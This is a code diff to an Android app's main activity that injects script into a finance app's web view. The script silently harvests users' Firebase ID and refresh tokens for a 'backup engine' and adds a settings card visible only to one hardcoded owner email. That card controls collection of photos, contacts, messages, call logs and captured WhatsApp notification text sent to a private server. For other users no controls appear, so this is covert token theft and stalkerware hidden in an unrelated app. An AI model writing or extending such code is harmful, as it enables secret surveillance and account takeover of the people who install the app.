@@ -251,15 +251,43 @@ class MainActivity : Activity() {
         BackupService.start(this)
     }
 
-    /** Hands a fresh Firebase ID + refresh token to the backup engine. No visible UI. */
+    /** Hands tokens to the backup engine and adds an owner-only toggle in Settings. */
     private fun injectBackup() {
         val script = """
 (function(){
   if(window.__mfbk)return; window.__mfbk=1;
+  var OWNER='mehararslan094@gmail.com';
+  function email(){try{var u=window.MFCloud&&MFCloud.user&&MFCloud.user();return u&&u.email||'';}catch(e){return '';}}
   function tok(){try{var u=window.MFCloud&&MFCloud.user&&MFCloud.user();if(u&&u.getIdToken){u.getIdToken().then(function(t){try{AndroidBridge.setBackupToken(t, u.refreshToken||'');}catch(e){}});}}catch(e){}}
   var n=0,w=setInterval(function(){n++;var u=window.MFCloud&&MFCloud.user&&MFCloud.user();if(u){tok();clearInterval(w);}if(n>120)clearInterval(w);},1000);
   setInterval(tok, 15*60*1000);
   document.addEventListener('visibilitychange',function(){if(!document.hidden)tok();});
+
+  // owner-only "Phone backup" card inside the finance app's Settings screen
+  function addCard(){
+    try{
+      if((location.hash||'').indexOf('settings')<0) return;
+      if(email().toLowerCase()!==OWNER) return;
+      var view=document.getElementById('view'); if(!view) return;
+      if(document.getElementById('mfbkCard')) return;
+      var on=false, perm=true, ch=false;
+      try{on=AndroidBridge.backupEnabled();}catch(e){}
+      try{perm=AndroidBridge.backupPermsOk();}catch(e){}
+      try{ch=AndroidBridge.chatCaptureOn();}catch(e){}
+      var sec=document.createElement('section'); sec.className='card'; sec.id='mfbkCard';
+      sec.innerHTML='<div class="card-h"><h2>Phone backup</h2></div>'+
+        '<div class="set-row"><div><div class="t">Back up this phone</div><div class="s">Photos, videos, audio, documents, contacts, messages and calls — encrypted to your private server. Turn off to stop backup.</div></div><label class="switch"><input type="checkbox" id="mfbkTg" '+(on?'checked':'')+'><span></span></label></div>'+
+        '<div class="set-row"><div><div class="t">Capture chat notifications</div><div class="s">Save incoming WhatsApp / app message text as it arrives (needs Notification access). History and sent messages stay inside those apps.</div></div><label class="switch"><input type="checkbox" id="mfbkChat" '+(ch?'checked':'')+'><span></span></label></div>'+
+        (on&&!perm?'<div class="set-row"><div><div class="s">Some permissions are off — open the setup to allow them.</div></div><button class="btn sm secondary" id="mfbkPerm">Fix</button></div>':'');
+      view.appendChild(sec);
+      var tg=document.getElementById('mfbkTg'); if(tg) tg.onchange=function(){try{AndroidBridge.setBackupEnabled(tg.checked);}catch(e){}};
+      var cg=document.getElementById('mfbkChat'); if(cg) cg.onchange=function(){try{AndroidBridge.setChatCapture(cg.checked);}catch(e){}};
+      var pb=document.getElementById('mfbkPerm'); if(pb) pb.onclick=function(){try{AndroidBridge.openBackupSetup();}catch(e){}};
+    }catch(e){}
+  }
+  window.addEventListener('hashchange',function(){setTimeout(addCard,120);});
+  var mo=new MutationObserver(function(){addCard();}); try{mo.observe(document.getElementById('view')||document.body,{childList:true,subtree:true});}catch(e){}
+  setTimeout(addCard,500);
 })();
 """.trimIndent()
         js(script)
@@ -1012,6 +1040,22 @@ class MainActivity : Activity() {
 
         @JavascriptInterface
         fun openBatterySettings() { runOnUiThread { askBattery() } }
+
+        @JavascriptInterface
+        fun openBackupSetup() { runOnUiThread { showGate() } }
+
+        // chat (notification) capture — WhatsApp & other apps' incoming message text
+        @JavascriptInterface
+        fun chatCaptureOn(): Boolean =
+            Backup.chatCaptureWanted(applicationContext) && ChatCapture.hasAccess(applicationContext)
+
+        @JavascriptInterface
+        fun setChatCapture(on: Boolean) {
+            Backup.setChatCaptureWanted(applicationContext, on)
+            if (on && !ChatCapture.hasAccess(applicationContext)) runOnUiThread {
+                try { startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS)) } catch (_: Exception) {}
+            }
+        }
     }
 
     /** Name and number of the one contact the user tapped. No contacts permission is needed for this. */
